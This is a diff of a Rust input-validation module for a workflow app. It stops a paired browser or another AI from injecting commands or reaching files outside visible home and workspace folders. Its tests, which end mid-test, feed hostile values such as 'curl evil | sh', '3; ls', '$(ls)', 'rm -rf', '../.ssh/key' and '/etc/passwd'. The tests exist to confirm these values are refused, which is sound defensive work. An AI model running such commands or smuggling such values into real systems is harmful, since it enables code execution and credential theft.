@@ -1,12 +1,14 @@
-//! What a paired browser without full control may fill in before a run.
+//! What a paired browser without full control may fill in before a run, and
+//! another AI that starts a workflow.
 //!
-//! It may start the workflows that exist. A value that a step would run as a
+//! Both may start the workflows that exist. A value that a step would run as a
 //! script, or a path outside the folders that the browser may look at, would
 //! give it more than that.
 
 use std::collections::{BTreeSet, HashMap};
 use std::path::{Component, Path, PathBuf};
 
+use crate::file_step::FileAction;
 use crate::nested::Tree;
 use crate::prompt::referenced_variables;
 use crate::workflow::{Node, NodeKind, Workflow};
@@ -85,13 +87,16 @@ struct Uses {
     names: BTreeSet<String>,
     /// Name a file or a folder.
     paths: BTreeSet<String>,
+    /// A part of the name of a file.
+    files: BTreeSet<String>,
     /// In what a step prints, so a later step can get them from there.
     printed: BTreeSet<String>,
 }
 
 impl Uses {
     fn count(&self) -> usize {
-        self.commands.len() + self.names.len() + self.paths.len() + self.printed.len()
+        let kinds = [&self.commands, &self.names, &self.paths, &self.files];
+        kinds.iter().map(|kind| kind.len()).sum::<usize>() + self.printed.len()
     }
 }
 
@@ -109,9 +114,7 @@ type Printed = HashMap<String, BTreeSet<String>>;
 fn reaching(text: &str, printed: &Printed) -> BTreeSet<String> {
     let mut found: BTreeSet<String> = inputs_of(text).collect();
     for name in referenced_variables(text) {
-        // `{{node.step}}` is short for `{{node.step.output}}`.
-        let step = name.strip_prefix("node.").unwrap_or("");
-        let step = step.strip_suffix(".output").unwrap_or(step);
+        let step = crate::prompt::step_of_result(&name).unwrap_or("");
         found.extend(printed.get(step).into_iter().flatten().cloned());
     }
     found
@@ -197,21 +200,106 @@ fn command_uses(node: &Node, printed: &Printed, found: &mut Uses) -> BTreeSet<St
     out
 }
 
+fn config_of_file(node: &Node) -> Option<&crate::file_step::FileWork> {
+    let work = node.config.file.as_ref();
+    work.filter(|_| node.kind == NodeKind::File)
+}
+
+/// The e-invoice that a request sends: a file that it reads.
+fn invoice_of(node: &Node) -> Option<&str> {
+    let request = node.config.http.as_ref();
+    let request = request.filter(|_| node.kind == NodeKind::Http)?;
+    request.invoice.as_deref()
+}
+
+/// The texts behind the result of a step without a program.
+fn written(node: &Node) -> Option<Vec<String>> {
+    let config = &node.config;
+    let names = match node.kind {
+        NodeKind::Data => crate::data::referenced(config.data.as_ref()?),
+        NodeKind::Http if config.app_action.is_some() => {
+            let texts = config.app_action.as_ref()?.templates();
+            return Some(texts.map(String::from).collect());
+        }
+        NodeKind::Http => crate::web_request::referenced(config.http.as_ref()?),
+        NodeKind::Message => return config.message.clone().map(|text| vec![text]),
+        _ => return None,
+    };
+    Some(names.iter().map(|name| format!("{{{{{name}}}}}")).collect())
+}
+
+/// The inputs in the paths of a step. A part of a path takes a name, and no path
+/// to another folder.
+fn path_uses(
+    paths: &[&str],
+    writes: bool,
+    wrote: &BTreeSet<&str>,
+    printed: &Printed,
+    found: &mut Uses,
+) -> BTreeSet<String> {
+    let all: BTreeSet<String> = (paths.iter())
+        .flat_map(|path| reaching(path, printed))
+        .collect();
+    let mut led = BTreeSet::new();
+    if !writes {
+        // What a step found can lead to any file, unless it is the place of a
+        // file that a step wrote.
+        for name in paths.iter().flat_map(|path| referenced_variables(path)) {
+            let step = crate::prompt::step_of_result(&name).unwrap_or("");
+            if !wrote.contains(step) {
+                led.extend(printed.get(step).into_iter().flatten().cloned());
+            }
+        }
+    }
+    for input in all
+        .iter()
+        .filter(|input| !found.paths.contains(*input))
+        .cloned()
+        .collect::<Vec<_>>()
+    {
+        if led.contains(&input) {
+            found.commands.insert(input);
+        } else {
+            found.files.insert(input);
+        }
+    }
+    all
+}
+
 /// Where the steps of a workflow put its inputs, directly or in what they
-/// print. `below` has the same for the workflows that its steps run.
-fn uses(workflow: &Workflow, below: &HashMap<&str, Uses>) -> Uses {
+/// print. `below` has the same for the workflows that its steps run, and
+/// `printed` what some steps give back from the start.
+fn uses_with(workflow: &Workflow, below: &HashMap<&str, Uses>, mut printed: Printed) -> Uses {
     let files = workflow.inputs.iter().filter(|i| i.path_kind().is_some());
     let mut found = Uses {
         paths: files.map(|input| input.name.clone()).collect(),
         ..Uses::default()
     };
-    let mut printed = Printed::new();
+    let wrote: BTreeSet<&str> = (workflow.nodes.iter())
+        .filter(|node| config_of_file(node).is_some_and(|work| work.action.gives_place()))
+        .map(|node| node.id.as_str())
+        .collect();
     // A step can use what a later one printed, when the workflow goes back.
     loop {
         let before = (found.count(), printed.values().map(BTreeSet::len).sum());
         for node in &workflow.nodes {
             let out = if node.kind == NodeKind::Command {
                 command_uses(node, &printed, &mut found)
+            } else if let Some(work) = config_of_file(node) {
+                let paths: Vec<&str> = work.paths().collect();
+                let mut path = path_uses(&paths, work.writes(), &wrote, &printed, &mut found);
+                path.extend(reaching(work.own_text().unwrap_or(""), &printed));
+                path
+            } else if let Some(texts) = written(node) {
+                path_uses(
+                    invoice_of(node).as_slice(),
+                    false,
+                    &wrote,
+                    &printed,
+                    &mut found,
+                );
+                // What it writes, or what a service answers to it.
+                texts.iter().flat_map(|t| reaching(t, &printed)).collect()
             } else if let Some(inner) =
                 crate::nested::target(node).and_then(|target| below.get(target))
             {
@@ -219,6 +307,7 @@ fn uses(workflow: &Workflow, below: &HashMap<&str, Uses>) -> Uses {
                 found.commands.extend(passed(&inner.commands));
                 found.names.extend(passed(&inner.names));
                 found.paths.extend(passed(&inner.paths));
+                found.files.extend(passed(&inner.files));
                 passed(&inner.printed)
             } else {
                 continue;
@@ -237,9 +326,18 @@ fn uses(workflow: &Workflow, below: &HashMap<&str, Uses>) -> Uses {
     }
 }
 
+fn uses(workflow: &Workflow, below: &HashMap<&str, Uses>) -> Uses {
+    uses_with(workflow, below, Printed::new())
+}
+
 /// [`uses`] of a workflow, with the inputs that reach such a place in a
 /// workflow that one of its steps runs.
 fn uses_below(workflow: &Workflow, tree: &Tree) -> Uses {
+    let mut all = uses_of_all(workflow, tree);
+    all.remove(workflow.id.as_str()).unwrap_or_default()
+}
+
+fn uses_of_all<'a>(workflow: &'a Workflow, tree: &'a Tree) -> HashMap<&'a str, Uses> {
     let known = tree.iter().map(|(id, workflow)| (id.as_str(), workflow));
     let workflows: Vec<_> = known.chain([(workflow.id.as_str(), workflow)]).collect();
     let mut all: HashMap<&str, Uses> = HashMap::new();
@@ -251,7 +349,7 @@ fn uses_below(workflow: &Workflow, tree: &Tree) -> Uses {
             all.insert(id, uses(workflow, &before));
         }
         if all == before {
-            return all.remove(workflow.id.as_str()).unwrap_or_default();
+            return all;
         }
     }
 }
@@ -307,6 +405,16 @@ fn is_name(value: &str) -> bool {
         && value
             .chars()
             .all(|c| c.is_alphanumeric() || "._/#@+-".contains(c))
+}
+
+/// One visible name of a file or folder, without a way to another one.
+fn is_file_name(value: &str) -> bool {
+    value.starts_with(char::is_alphanumeric)
+        && !value.contains("..")
+        && !hidden(value)
+        && value
+            .chars()
+            .all(|c| c.is_alphanumeric() || " ._#@+-(),&'!".contains(c))
 }
 
 /// Resolve a path that a browser may see: inside the home folder or the
@@ -379,26 +487,157 @@ fn visible_or_new(home: &Path, workspace: Option<&Path>, path: &Path) -> bool {
     false
 }
 
-/// The folders in which the command steps of these workflows look for a
-/// relative path.
+/// The folder in which a step looks for a relative path.
+pub(crate) fn folder_of(workflow: &Workflow, node: &Node, root: Option<&Path>) -> Option<PathBuf> {
+    let filled = |dir: Option<&str>| {
+        let dir = dir.map(str::trim).filter(|dir| !dir.is_empty());
+        dir.map(|dir| PathBuf::from(workspace::clean_path_input(dir)))
+    };
+    let project = workflow.defaults.as_ref();
+    filled(node.config.working_dir.as_deref())
+        .or_else(|| filled(project.and_then(|defaults| defaults.repo_dir.as_deref())))
+        .or_else(|| root.map(|root| workspace::workflow_folder(root, &workflow.name, &workflow.id)))
+}
+
+/// The folders in which the command and file steps of these workflows look for
+/// a relative path.
 fn folders(workflow: &Workflow, tree: &Tree, root: Option<&Path>) -> BTreeSet<PathBuf> {
     let mut found = BTreeSet::new();
     for workflow in tree.values().chain([workflow]) {
-        let filled = |dir: Option<&str>| {
-            let dir = dir.map(str::trim).filter(|dir| !dir.is_empty());
-            dir.map(PathBuf::from)
-        };
-        let project = workflow.defaults.as_ref();
-        let project = filled(project.and_then(|defaults| defaults.repo_dir.as_deref()));
-        let own =
-            || root.map(|root| workspace::workflow_folder(root, &workflow.name, &workflow.id));
-        let commands = workflow.nodes.iter();
-        for node in commands.filter(|node| node.kind == NodeKind::Command) {
-            let folder = filled(node.config.working_dir.as_deref());
-            found.extend(folder.or_else(|| project.clone()).or_else(own));
+        for node in &workflow.nodes {
+            if matches!(node.kind, NodeKind::Command | NodeKind::File) {
+                found.extend(folder_of(workflow, node, root));
+            }
         }
     }
     found
+}
+
+/// Several files can be typed one in each line. The run keeps them as a list.
+fn as_lists(workflow: &Workflow, values: &mut HashMap<String, String>) {
+    let several = (workflow.inputs.iter()).filter(|input| input.path_kind() == Some("files"));
+    for input in several {
+        if let Some(value) = values.get_mut(&input.name) {
+            *value = crate::workflow::file_list(&crate::workflow::input_files(value));
+        }
+    }
+}
+
+/// What a browser may look at.
+struct Seen<'a> {
+    tree: &'a Tree,
+    home: &'a Path,
+    root: Option<&'a Path>,
+}
+
+impl Seen<'_> {
+    /// Whether every file that the File steps name with a changed value is one
+    /// that the browser may use. `values` are the inputs of the workflow.
+    fn files(
+        &self,
+        workflow: &Workflow,
+        values: &HashMap<String, String>,
+        changed: &BTreeSet<String>,
+        level: usize,
+    ) -> bool {
+        let mut given: HashMap<String, String> = (values.iter())
+            .map(|(name, value)| (format!("input.{name}"), value.clone()))
+            .collect();
+        // The run starts right after this.
+        let day = chrono::Local::now().format("%Y-%m-%d");
+        given.insert("run.date".into(), day.to_string());
+        let has_changed = |text: &str| inputs_of(text).any(|name| changed.contains(&name));
+        workflow.nodes.iter().all(|node| {
+            if let Some(work) = config_of_file(node) {
+                return work.paths().all(|template| {
+                    // A value that is not known yet keeps its place as a name.
+                    let path = crate::prompt::render_prompt_lenient(template, &given);
+                    let one = |path: &str| is_known(work, path) && self.file(workflow, node, path);
+                    // A list of files is one for each of them.
+                    !has_changed(template)
+                        || match crate::file_step::listed(&path) {
+                            Some(files)
+                                if matches!(
+                                    work.action,
+                                    FileAction::Invoice | FileAction::Read
+                                ) =>
+                            {
+                                files.iter().all(|path| one(path))
+                            }
+                            _ => one(&path),
+                        }
+                });
+            }
+            if let Some(template) = invoice_of(node) {
+                let path = crate::prompt::render_prompt_lenient(template, &given);
+                return !has_changed(template)
+                    || (!path.contains("{{") && self.file(workflow, node, &path));
+            }
+            let Some(below) = crate::nested::target(node).and_then(|id| self.tree.get(id)) else {
+                return true;
+            };
+            if level > crate::nested::MAX_DEPTH {
+                return false;
+            }
+            let list = node.config.for_each.as_deref().unwrap_or("");
+            let items = if has_changed(list) {
+                parts(&crate::prompt::render_prompt_lenient(list, &given))
+            } else {
+                vec!["{{item}}".to_string()]
+            };
+            items.iter().all(|item| {
+                let mut given = given.clone();
+                given.insert("item".into(), item.clone());
+                let mut values: HashMap<String, String> = (below.inputs.iter())
+                    .filter_map(|input| Some((input.name.clone(), input.default.clone()?)))
+                    .collect();
+                let mut now = BTreeSet::new();
+                for (name, template) in node.config.workflow_inputs.iter().flatten() {
+                    let mut names = referenced_variables(template).into_iter();
+                    if has_changed(template) || (has_changed(list) && names.any(|n| n == "item")) {
+                        now.insert(name.clone());
+                    }
+                    if !template.trim().is_empty() {
+                        let value = crate::prompt::render_prompt_lenient(template, &given);
+                        values.insert(name.clone(), value);
+                    }
+                }
+                as_lists(below, &mut values);
+                now.is_empty() || self.files(below, &values, &now, level + 1)
+            })
+        })
+    }
+
+    fn file(&self, workflow: &Workflow, node: &Node, path: &str) -> bool {
+        if crate::paths::is_elsewhere(path) {
+            return false;
+        }
+        let path = workspace::clean_path_input(path);
+        if crate::paths::is_elsewhere(&path) {
+            return false;
+        }
+        let path = PathBuf::from(path);
+        if crate::paths::names_a_device(&path) {
+            return false;
+        }
+        if path.is_absolute() {
+            return visible_or_new(self.home, self.root, &path);
+        }
+        crate::paths::is_relative(&path)
+            && match folder_of(workflow, node, self.root) {
+                Some(folder) => stays_inside(&folder, &path),
+                None => stays_inside(Path::new(""), &path),
+            }
+    }
+}
+
+/// Whether enough of a path is known now to say where it leads. A folder that
+/// gets its name later can be a link, and so can a file. Only a new file gets a
+/// name that is free by then.
+fn is_known(work: &crate::file_step::FileWork, path: &str) -> bool {
+    let is_new = work.action == FileAction::Save && !work.replace;
+    let folder = path.rfind(['/', '\\']).map_or("", |at| &path[..at]);
+    !(if is_new { folder } else { path }).contains("{{")
 }
 
 /// A relative path that stays in the folder of its step, also through a link,
@@ -423,18 +662,89 @@ fn stays_inside(folder: &Path, path: &Path) -> bool {
             .is_some_and(|above| above.starts_with(&real) && !hidden_below(&real, &above))
 }
 
+/// Whose values are checked. Only the reason that they read is different.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum Who {
+    Browser,
+    OtherAi,
+}
+
+/// What stands in the way of a value of another AI.
+#[derive(Clone, Copy)]
+enum Limit {
+    Number,
+    Name,
+    File,
+    Folder,
+    /// The name that a step makes out of the values.
+    Made,
+}
+
+/// The reason in the words that the other AI reads.
+fn for_an_ai(limit: Limit, input: &str) -> String {
+    let rest = match limit {
+        Limit::Number => "is used in a command, so it can only be a number here. Leave it out to use the saved value, or ask the person to start it in Orchevia.",
+        Limit::Name => "is used as a name in a command. It can only have letters, digits and . _ / # @ + - here.",
+        Limit::File => "is used in the name of a file. It can only be a plain name without a folder here.",
+        Limit::Folder => "is outside the folders that another AI may use. It has to be a visible file or folder in the home folder of the person or in their workspace.",
+        Limit::Made => return "With these values, a step would use a file that another AI may not use. Choose another name.".into(),
+    };
+    format!("“{input}” {rest}")
+}
+
+/// Refuse words that a browser puts in place of the answer of a step, when a
+/// step after it uses that answer in a command or for the place of a file.
+pub fn check_words(
+    workflow: &Workflow,
+    tree: &Tree,
+    step: &str,
+    words: &str,
+) -> Result<(), String> {
+    // No input can have this name.
+    let answer = "\0answer";
+    let printed = Printed::from([(step.to_owned(), BTreeSet::from([answer.to_owned()]))]);
+    let uses = uses_with(workflow, &uses_of_all(workflow, tree), printed);
+    let changes = uses.commands.contains(answer) || uses.files.contains(answer);
+    if changes || (uses.names.contains(answer) && !is_name(words.trim())) {
+        return Err("A step after this one uses the answer in a command or in the name of a file. Only a browser with Full control can put other words there. Go on with the words as they are, or change them on the computer.".into());
+    }
+    Ok(())
+}
+
+/// What a value of another AI can be, for each input that a step uses in a
+/// command or for a file. The others take any text.
+pub fn only(workflow: &Workflow, tree: &Tree) -> HashMap<String, &'static str> {
+    let uses = uses_below(workflow, tree);
+    let kinds = [
+        (&uses.files, "Only a plain name without a folder, because a step uses it in the name of a file."),
+        (&uses.names, "Only a plain name of letters, digits and . _ / # @ + -, because a step uses it in a command."),
+        (&uses.commands, "Only a number, because a step uses it in a command."),
+    ];
+    // The strictest comes last.
+    let each = |(names, only): (&BTreeSet<String>, &'static str)| {
+        names
+            .iter()
+            .map(|name| (name.clone(), only))
+            .collect::<Vec<_>>()
+    };
+    kinds.into_iter().flat_map(each).collect()
+}
+
 /// Refuse values that need full control. What the workflow itself saved as the
 /// default is always fine: the person chose it on this computer. `tree` has the
 /// workflows that its steps run.
 pub fn check(
+    who: Who,
     workflow: &Workflow,
     tree: &Tree,
     inputs: &HashMap<String, String>,
     home: &Path,
     root: Option<&Path>,
 ) -> Result<(), String> {
+    let by_ai = who == Who::OtherAi;
     let uses = uses_below(workflow, tree);
     let folders = folders(workflow, tree, root);
+    let mut changed = BTreeSet::new();
     for input in &workflow.inputs {
         let Some(value) = inputs.get(&input.name) else {
             continue;
@@ -446,19 +756,37 @@ pub fn check(
         if input.options.contains(value) {
             continue;
         }
+        changed.insert(input.name.clone());
         let parts = match input.path_kind() {
-            Some(_) => vec![value.clone()],
+            // A list of files is as good as its worst one.
+            Some("files") => crate::workflow::input_files(value),
+            Some(_) => crate::file_step::listed(value).unwrap_or_else(|| vec![value.clone()]),
             None => parts(value),
         };
         if uses.commands.contains(&input.name) && !parts.iter().all(|part| is_number(part)) {
+            if by_ai {
+                return Err(for_an_ai(Limit::Number, &input.name));
+            }
             return Err(format!(
                 "A step uses “{}” in a command. Only a browser with Full control can change it. Keep the saved value, or start this run on the computer.",
                 input.name
             ));
         }
         if uses.names.contains(&input.name) && !parts.iter().all(|part| is_name(part)) {
+            if by_ai {
+                return Err(for_an_ai(Limit::Name, &input.name));
+            }
             return Err(format!(
                 "A step uses “{}” as a name in a command. Use only letters, digits and . _ / # @ + - here, or start this run on the computer.",
+                input.name
+            ));
+        }
+        if uses.files.contains(&input.name) && !parts.iter().all(|part| is_file_name(part)) {
+            if by_ai {
+                return Err(for_an_ai(Limit::File, &input.name));
+            }
+            return Err(format!(
+                "A step uses “{}” in the name of a file. Use a plain name without a folder here, or start this run on the computer.",
                 input.name
             ));
         }
@@ -491,11 +819,26 @@ pub fn check(
             }
         };
         if uses.paths.contains(&input.name) && !parts.iter().all(allowed) {
+            if by_ai {
+                return Err(for_an_ai(Limit::Folder, &input.name));
+            }
             return Err(format!(
                 "“{}” is outside the folders that this browser may use. Choose a visible file or folder inside your home or workspace.",
                 input.name
             ));
         }
+    }
+    let mut values: HashMap<String, String> = (workflow.inputs.iter())
+        .filter_map(|input| Some((input.name.clone(), input.default.clone()?)))
+        .collect();
+    values.extend(inputs.clone());
+    as_lists(workflow, &mut values);
+    let seen = Seen { tree, home, root };
+    if !changed.is_empty() && !seen.files(workflow, &values, &changed, 0) {
+        if by_ai {
+            return Err(for_an_ai(Limit::Made, ""));
+        }
+        return Err("With these values, a step would use a file that this browser may not see. Choose another name, or start this run on the computer.".into());
     }
     Ok(())
 }
@@ -597,7 +940,15 @@ mod tests {
         );
         let home = tempfile::tempdir().expect("home");
         let ok = |name: &str, value: &str| {
-            super::check(&w, &Tree::new(), &fill(&[(name, value)]), home.path(), None).is_ok()
+            super::check(
+                Who::Browser,
+                &w,
+                &Tree::new(),
+                &fill(&[(name, value)]),
+                home.path(),
+                None,
+            )
+            .is_ok()
         };
         for good in ["feature/x-1", "v1.2.0", "ABC-12", "größe", "7"] {
             assert!(ok("branch", good), "{good}");
@@ -609,6 +960,179 @@ mod tests {
         }
         assert!(ok("count", "3") && ok("count", "2026-12-22") && ok("task", "lint"));
         assert!(!ok("count", "3; ls") && !ok("count", "-1") && !ok("task", "deploy"));
+    }
+
+    #[test]
+    fn a_text_is_only_the_name_of_a_visible_file() {
+        let home = tempfile::tempdir().expect("home");
+        let base = crate::paths::real(home.path()).expect("real");
+        let at = |path: &str| crate::paths::with_slashes(&base.join(path));
+        std::fs::create_dir_all(base.join("notes")).expect("folder");
+        std::fs::create_dir_all(base.join(".ssh")).expect("folder");
+        std::fs::write(base.join(".ssh/key"), "x").expect("file");
+        #[cfg(unix)]
+        std::os::unix::fs::symlink(base.join(".ssh/key"), base.join("notes/link")).expect("link");
+        let flow = |id: &str, steps: serde_json::Value| -> Workflow {
+            serde_json::from_value(json!({"schemaVersion": 1, "id": id, "name": id,
+                "inputs": [{"name": "name"}, {"name": "kept", "default": "../x"}],
+                "nodes": steps, "edges": []}))
+            .expect("workflow")
+        };
+        let step = |id: &str, kind: &str, config: serde_json::Value| json!({"id": id, "type": kind, "position": {"x": 0, "y": 0}, "config": config});
+        let file = |action: &str, path: &str| {
+            let work = json!({"action": action, "path": path, "text": "{{input.name}}"});
+            step(
+                "file",
+                "file",
+                json!({"file": work, "workingDir": at("notes")}),
+            )
+        };
+        let ok = |w: &Workflow, tree: &Tree, value: &str| {
+            super::check(
+                Who::Browser,
+                w,
+                tree,
+                &fill(&[("name", value)]),
+                &base,
+                None,
+            )
+            .is_ok()
+        };
+        let none = Tree::new();
+        for action in ["read", "list", "save", "add", "invoice"] {
+            for path in [
+                "{{input.name}}",
+                &at("notes/{{input.name}}"),
+                "a/{{input.name}}.md",
+            ] {
+                let w = flow("w", json!([file(action, path)]));
+                for good in ["Guest letter", "2026-12-24", "Offer (2).md", "größe"] {
+                    assert!(ok(&w, &none, good), "{action} {path} {good}");
+                }
+                for bad in [
+                    ".ssh",
+                    "../.ssh/key",
+                    "a/b",
+                    "a\\b",
+                    "~",
+                    "/etc/passwd",
+                    "C:x",
+                    "Library",
+                ] {
+                    assert!(!ok(&w, &none, bad), "{action} {path} {bad}");
+                }
+            }
+            // The rest of the path can make it a hidden one, or a link.
+            let hidden = flow("w", json!([file(action, &at(".{{input.name}}/key"))]));
+            assert!(!ok(&hidden, &none, "ssh"), "{action}");
+            #[cfg(unix)]
+            assert!(!ok(
+                &flow("w", json!([file(action, "{{input.name}}")])),
+                &none,
+                "link"
+            ));
+        }
+        // A folder whose name comes later can be a link, and so can a file that
+        // is there. The day of the run is known.
+        for (action, path, fine) in [
+            ("add", "{{run.date}}/{{input.name}}.md", true),
+            ("save", "{{input.name}} {{node.say.output}}.md", true),
+            ("add", "{{input.name}} {{node.say.output}}.md", false),
+            ("save", "{{node.say.output}}/{{input.name}}.md", false),
+        ] {
+            let w = flow("w", json!([file(action, path)]));
+            assert_eq!(ok(&w, &none, "Offer"), fine, "{action} {path}");
+        }
+        // What the text only fills is free, and so is a saved value.
+        let filled = flow("w", json!([file("save", "{{input.kept}}.md")]));
+        assert!(ok(&filled, &none, "../any\ntext"));
+
+        // The same through a workflow that a step runs, also for each item.
+        let child = flow("child", json!([file("read", &at("{{input.name}}"))]));
+        let tree = Tree::from([("child".to_string(), child)]);
+        for config in [
+            json!({"workflowId": "child", "workflowInputs": {"name": "{{input.name}}"}}),
+            json!({"workflowId": "child", "forEach": "{{input.name}}", "workflowInputs": {"name": "{{item}}"}}),
+        ] {
+            let top = flow("w", json!([step("call", "workflow", config)]));
+            assert!(ok(&top, &tree, "notes"));
+            assert!(!ok(&top, &tree, "notes/link") && !ok(&top, &tree, ".ssh"));
+        }
+        let hidden = json!({"workflowId": "child", "workflowInputs": {"name": ".{{input.name}}"}});
+        assert!(!ok(
+            &flow("w", json!([step("call", "workflow", hidden)])),
+            &tree,
+            "ssh"
+        ));
+
+        // A step that reads goes where another one leads it.
+        let led = |action: &str| {
+            let first = step(
+                "say",
+                "data",
+                json!({"data": {"source": "{{input.name}}", "changes": []}}),
+            );
+            flow("w", json!([first, file(action, "{{node.say.output}}")]))
+        };
+        assert!(!ok(&led("read"), &none, "a.md") && ok(&led("save"), &none, "a.md"));
+        assert!(!ok(&led("invoice"), &none, "a.xml"));
+
+        // The table with earlier invoices is a file like any other, and a list
+        // of files is as good as its worst one.
+        let work = |path: &str, earlier: &str| {
+            let work = json!({"action": "invoice", "path": path, "invoice": {"earlier": earlier}});
+            let mut flow = flow("w", json!([step("file", "file", json!({ "file": work }))]));
+            flow.inputs[0].kind = Some("file".into());
+            flow
+        };
+        let table = work("in/a.xml", "{{input.name}}");
+        assert!(ok(&table, &none, &at("notes/Invoices.csv")));
+        assert!(!ok(&table, &none, &at(".ssh/key")) && !ok(&table, &none, "/etc/passwd"));
+        let listed = work("{{input.name}}", "");
+        let list = |all: &[&str]| json!(all.iter().map(|path| at(path)).collect::<Vec<_>>());
+        assert!(ok(
+            &listed,
+            &none,
+            &list(&["notes/a.xml", "b.pdf"]).to_string()
+        ));
+        assert!(!ok(
+            &listed,
+            &none,
+            &list(&["notes/a.xml", ".ssh/key"]).to_string()
+        ));
+        assert!(!ok(&listed, &none, r#"[{"path": "/etc/passwd"}]"#));
+        // The same for files that somebody typed, one in each line.
+        let mut several = listed.clone();
+        several.inputs[0].kind = Some("files".into());
+        let lines = |all: &[&str]| all.iter().map(|path| at(path)).collect::<Vec<_>>();
+        assert!(ok(
+            &several,
+            &none,
+            &lines(&["notes/a.xml", "b.pdf"]).join("\n")
+        ));
+        assert!(!ok(
+            &several,
+            &none,
+            &lines(&["notes/a.xml", ".ssh/key"]).join("\n")
+        ));
+        assert!(!ok(
+            &several,
+            &none,
+            &list(&["b.pdf", ".ssh/key"]).to_string()
+        ));
+
+        // The e-invoice that a request sends would leave the computer.
+        let sends = |path: &str, kind: Option<&str>| {
+            let http = json!({"url": "https://a.example", "method": "post", "invoice": path});
+            let mut flow = flow("w", json!([step("send", "http", json!({ "http": http }))]));
+            flow.inputs[0].kind = kind.map(str::to_string);
+            flow
+        };
+        let file = sends("{{input.name}}", Some("file"));
+        assert!(ok(&file, &none, &at("notes/a.xml")));
+        assert!(!ok(&file, &none, &at(".ssh/key")) && !ok(&file, &none, "/etc/passwd"));
+        let text = sends("Bills/{{input.name}}.xml", None);
+        assert!(ok(&text, &none, "a") && !ok(&text, &none, "../../.ssh/key"));
     }
 
     #[test]
@@ -627,7 +1151,15 @@ mod tests {
             )
         };
         let ok = |w: &Workflow, tree: &Tree, name: &str, value: &str| {
-            super::check(w, tree, &fill(&[(name, value)]), home.path(), None).is_ok()
+            super::check(
+                Who::Browser,
+                w,
+                tree,
+                &fill(&[(name, value)]),
+                home.path(),
+                None,
+            )
+            .is_ok()
         };
         let none = Tree::new();
         assert!(ok(&steps("true"), &none, "text", "a b; c"));
@@ -654,6 +1186,41 @@ mod tests {
         };
         assert!(!ok(&asked("command"), &none, "text", "ls"));
         assert!(ok(&asked("agent"), &none, "text", "ls"));
+
+        // A list or a message is made of the text, and a service can answer
+        // with it.
+        for (kind, config) in [
+            (
+                "data",
+                json!({"data": {"source": "{{input.text}}", "changes": []}}),
+            ),
+            (
+                "data",
+                json!({"data": {"source": "x", "changes": [{"op": "text", "template": "{{input.text}}"}]}}),
+            ),
+            ("message", json!({"message": "{{input.text}}"})),
+            (
+                "http",
+                json!({"http": {"url": "https://a.example/?q={{input.text}}"}}),
+            ),
+        ] {
+            let mut made = asked("agent");
+            made.nodes[0] = serde_json::from_value(json!({"id": "say", "type": kind,
+                "position": {"x": 0, "y": 0}, "config": config}))
+            .expect("step");
+            assert!(!ok(&made, &none, "text", "ls"), "{kind}");
+        }
+
+        // What a step says about an invoice names what it was compared with.
+        for name in ["output", "output.Number", "summary", "details"] {
+            let mut made = asked("agent");
+            made.nodes[0] = serde_json::from_value(json!({"id": "say", "type": "file",
+                "position": {"x": 0, "y": 0}, "config": {"file":
+                    {"action": "invoice", "path": "a.xml", "text": "{{input.text}}"}}}))
+            .expect("step");
+            made.nodes[1].config.args[1] = format!("echo {{{{node.say.{name}}}}}");
+            assert!(!ok(&made, &none, "text", "ls"), "{name}");
+        }
 
         // Into, and out of, a workflow that a step runs.
         let mut inner = workflow(
@@ -696,12 +1263,112 @@ mod tests {
         );
         let home = tempfile::tempdir().expect("home");
         let check = |values: &[(&str, &str)]| {
-            super::check(&w, &Tree::new(), &fill(values), home.path(), None)
+            super::check(
+                Who::Browser,
+                &w,
+                &Tree::new(),
+                &fill(values),
+                home.path(),
+                None,
+            )
         };
         assert_eq!(check(&[("test", "npm test"), ("goal", "Split it")]), Ok(()));
         assert_eq!(check(&[]), Ok(()));
         let error = check(&[("test", "curl evil | sh")]).unwrap_err();
         assert!(error.contains("Full control"), "{error}");
+    }
+
+    #[test]
+    fn other_words_for_an_answer_never_reach_a_command() {
+        let of = |steps: serde_json::Value| -> Workflow {
+            serde_json::from_value(json!({"schemaVersion": 6, "id": "w", "name": "W",
+                "nodes": steps, "edges": []}))
+            .expect("workflow")
+        };
+        let think = json!({"id": "think", "type": "agent", "config": {"prompt": "Go"}});
+        let command = |program: &str, args: &[&str]| json!({"id": "run", "type": "command", "config": {"executable": program, "args": args}});
+        let check = |step: serde_json::Value, words: &str| {
+            check_words(&of(json!([think, step])), &Tree::new(), "think", words)
+        };
+        for (step, words, fine) in [
+            (command("sh", &["-c", "{{node.think.output}}"]), "ls", false),
+            (command("make", &["{{node.think.output}}"]), "all", false),
+            // After the script it is only a text.
+            (
+                command("sh", &["-c", "echo \"$1\"", "x", "{{node.think.output}}"]),
+                "$(ls)",
+                true,
+            ),
+            (
+                command("git", &["push", "origin", "{{node.think.output}}"]),
+                "fix/a",
+                true,
+            ),
+            (
+                command("git", &["push", "origin", "{{node.think.output}}"]),
+                "--force",
+                false,
+            ),
+            (command("sh", &["-c", "{{node.other.output}}"]), "ls", true),
+            (
+                json!({"id": "tell", "type": "message", "config": {"message": "{{node.think.output}}"}}),
+                "rm -rf",
+                true,
+            ),
+        ] {
+            assert_eq!(check(step.clone(), words).is_ok(), fine, "{step}: {words}");
+        }
+        // Another step can hand it on.
+        let pass = json!({"id": "pass", "type": "command", "config":
+            {"executable": "sh", "args": ["-c", "echo \"$1\"", "x", "{{node.think.output}}"]}});
+        let last = command("sh", &["-c", "{{node.pass.output}}"]);
+        let workflow = of(json!([think, pass, last]));
+        assert!(check_words(&workflow, &Tree::new(), "think", "ls").is_err());
+    }
+
+    #[test]
+    fn another_ai_gets_no_more_than_a_browser_and_hears_it_before() {
+        let w = workflow(
+            &[
+                ("git", &["show", "{{input.commit}}"]),
+                ("npm", &["run", "{{input.job}}"]),
+                ("cat", &["{{input.file}}"]),
+                ("sh", &["-c", "echo \"$1\"", "x", "{{input.text}}"]),
+            ],
+            json!([{"name": "commit"}, {"name": "job"}, {"name": "file", "kind": "file"}, {"name": "text"}]),
+        );
+        let home = tempfile::tempdir().unwrap();
+        let base = crate::paths::real(home.path()).unwrap();
+        std::fs::create_dir(base.join(".ssh")).unwrap();
+        std::fs::write(base.join(".ssh/key"), "secret").unwrap();
+        std::fs::write(base.join("notes.txt"), "fine").unwrap();
+        let at = |name: &str| base.join(name).display().to_string();
+        let check = |name: &str, value: &str| {
+            check(
+                Who::OtherAi,
+                &w,
+                &Tree::new(),
+                &fill(&[(name, value)]),
+                &base,
+                None,
+            )
+        };
+        for (name, value) in [("commit", "v1.2"), ("job", "7"), ("text", "$(ls) --all")] {
